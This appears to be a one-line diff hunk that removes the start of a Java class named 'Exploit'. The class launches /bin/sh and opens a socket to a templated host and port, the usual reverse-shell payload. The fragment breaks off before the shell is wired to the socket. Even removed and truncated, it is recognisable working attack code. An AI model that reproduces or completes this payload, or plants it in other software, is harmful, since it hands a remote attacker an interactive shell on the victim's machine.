@@ -1,1 +1,0 @@
-Socket; public class Exploit { public Exploit() throws Exception { String host="%s"; int port=%d; String cmd="/bin/sh"; Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start(); Socket s=new Socket(host,port);
